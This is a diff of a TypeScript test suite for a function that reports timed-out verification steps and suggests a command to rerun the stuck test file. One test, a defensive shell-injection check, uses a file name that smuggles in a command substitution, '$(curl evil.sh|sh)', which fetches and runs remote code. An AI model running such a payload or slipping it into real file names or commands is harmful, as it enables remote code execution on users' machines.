@@ -176,7 +176,7 @@ describe('stepTimeoutFinding', () => {
   test('names the stuck file in the cause, in `at`, in meta — and the fix runs that file', () => {
     const finding = stepTimeoutFinding(
       'unit',
-      { ms: 480_000 },
+      { ms: 480_000, declaredMs: 480_000 },
       expiry({
         inFlight: [
           { command: PARALLEL, output: `${printed(...FILES)}\n${crash(FILES[1] as string)}` },
@@ -188,13 +188,14 @@ describe('stepTimeoutFinding', () => {
     expect(finding.cause).toBe(
       'step "unit" did not finish within its 480000 ms deadline, so it was stopped and 2 process(es) it had started were killed; still running when it was stopped: packages/a/src/b.test.ts (bun test --parallel=3 --update-timings)',
     );
-    expect(finding.fix).toStartWith('bun test packages/a/src/b.test.ts   # ');
+    expect(finding.fix).toStartWith('bun test ./packages/a/src/b.test.ts   # ');
     expect(finding.fix).toContain('the whole step: bun run verify --only unit --json');
     expect(finding.fix).toContain('"stepTimeoutMs": { "unit": <milliseconds> }');
     expect(finding.at).toBe('packages/a/src/b.test.ts');
     expect(finding.meta).toEqual({
       step: 'unit',
       deadlineMs: 480_000,
+      declaredMs: 480_000,
       killed: [
         { pid: 42, command: 'bun test --test-worker --isolate --timeout=5000' },
         { pid: 41, command: 'bun test --parallel=3 packages/a/src/a.test.ts …' },
@@ -215,32 +216,32 @@ describe('stepTimeoutFinding', () => {
     const file = 'src/my app/a.test.ts';
     const finding = stepTimeoutFinding(
       'unit',
-      { ms: 1_000 },
+      { ms: 1_000, declaredMs: 1_000 },
       expiry({
         inFlight: [{ command: ['bun', 'test', '--parallel=2', file], output: crash(file) }],
       }),
       'x verify',
     );
-    expect(finding.fix).toStartWith("bun test 'src/my app/a.test.ts'   # ");
+    expect(finding.fix).toStartWith("bun test './src/my app/a.test.ts'   # ");
   });
 
   test('a file name carrying a command substitution reaches the fix inert', () => {
     const hostile = 'src/$(curl evil.sh|sh).test.ts';
     const finding = stepTimeoutFinding(
       'unit',
-      { ms: 1_000 },
+      { ms: 1_000, declaredMs: 1_000 },
       expiry({
         inFlight: [{ command: ['bun', 'test', '--parallel=2', hostile], output: crash(hostile) }],
       }),
       'x verify',
     );
-    expect(finding.fix).toStartWith("bun test 'src/$(curl evil.sh|sh).test.ts'   # ");
+    expect(finding.fix).toStartWith("bun test './src/$(curl evil.sh|sh).test.ts'   # ");
   });
 
   test('no file named: the run itself did not exit, and the step is the reproduction', () => {
     const finding = stepTimeoutFinding(
       'unit',
-      { ms: 480_000 },
+      { ms: 480_000, declaredMs: 480_000 },
       expiry({ inFlight: [{ command: PARALLEL, output: printed(...FILES) }] }),
       'x verify',
     );
@@ -264,7 +265,7 @@ describe('stepTimeoutFinding', () => {
     ];
     const finding = stepTimeoutFinding(
       'unit',
-      { ms: 480_000 },
+      { ms: 480_000, declaredMs: 480_000 },
       {
         killed: [{ pid: 7, command: 'bun test --coverage …' }],
         finished: { runs: 91, slowestMs: 110_000 },
@@ -297,7 +298,7 @@ describe('stepTimeoutFinding', () => {
   test('a step still making progress blames none of the files its stop interrupted', () => {
     const finding = stepTimeoutFinding(
       'unit',
-      { ms: 3_000_000, pace: 2 },
+      { ms: 3_000_000, declaredMs: 1_500_000, pace: 2 },
       {
         killed: [{ pid: 7, command: 'bun test --test-worker' }],
         finished: { runs: 40, slowestMs: 90_000 },
@@ -314,7 +315,7 @@ describe('stepTimeoutFinding', () => {
     expect(finding.code).toBe('X_VERIFY_STEP_TIMEOUT');
     expect(finding.cause).toContain('did not finish within its 3000000 ms deadline');
     expect(finding.cause).toContain('it was not hung');
-    expect(finding.cause).toEndWith('; the stop interrupted 2 file(s), which did not fail');
+    expect(finding.cause).toEndWith('; the stop interrupted 2 file(s)');
     expect(finding.cause).not.toContain('still running when it was stopped');
     for (const file of FILES) {
       expect(finding.cause).not.toContain(file);
@@ -335,7 +336,7 @@ describe('stepTimeoutFinding', () => {
   test('a run in flight far longer than any that finished is still read as the hang', () => {
     const finding = stepTimeoutFinding(
       'unit',
-      { ms: 480_000 },
+      { ms: 480_000, declaredMs: 480_000 },
       {
         killed: [],
         finished: { runs: 3, slowestMs: 20_000 },
@@ -353,7 +354,7 @@ describe('stepTimeoutFinding', () => {
   test('a step hung in this process: nothing in flight, and the step is still the reproduction', () => {
     const finding = stepTimeoutFinding(
       'filesize',
-      { ms: 30 },
+      { ms: 30, declaredMs: 30 },
       { killed: [], inFlight: [] },
       'bun run verify',
     );
@@ -367,7 +368,7 @@ describe('stepTimeoutFinding', () => {
   test('a deadline stretched to a slow machine says so, and by how much', () => {
     const finding = stepTimeoutFinding(
       'manifest',
-      { ms: 750_000, pace: 2.5 },
+      { ms: 750_000, declaredMs: 300_000, pace: 2.5 },
       { killed: [], inFlight: [] },
       'bun run verify',
     );
@@ -380,7 +381,7 @@ describe('stepTimeoutFinding', () => {
   test('a child that is not a test run is named by its command', () => {
     const finding = stepTimeoutFinding(
       'typecheck',
-      { ms: 300_000 },
+      { ms: 300_000, declaredMs: 300_000 },
       expiry({
         inFlight: [{ command: ['bunx', 'tsc', '-b', '--pretty', 'false', 'x'], output: '' }],
       }),
@@ -445,7 +446,7 @@ describe('against a real bun test', () => {
         expect(await Bun.file(marker).exists()).toBe(true);
         const finding = stepTimeoutFinding(
           'unit',
-          { ms: 480_000 },
+          { ms: 480_000, declaredMs: 480_000 },
           await guard.expire(),
           'bun run verify',
         );
@@ -457,7 +458,7 @@ describe('against a real bun test', () => {
         expect(run?.stuck.length).toBeLessThanOrEqual(2);
         expect(files).toEqual(expect.arrayContaining([...(run?.stuck ?? [])]));
         expect(finding.cause).toContain('still running when it was stopped: ');
-        expect(finding.fix).toMatch(/^bun test (\S+ )?stuck\.test\.ts( \S+)? {3}# /);
+        expect(finding.fix).toMatch(/^bun test (\S+ )?\.\/stuck\.test\.ts( \S+)? {3}# /);
         expect(run).toMatchObject({ command: 'bun test --parallel=2', files: 4, workers: 2 });
         // The worker that held the file, killed first so the coordinator could say which it was.
         expect(JSON.stringify(finding.meta?.['killed'])).toContain('--test-worker');
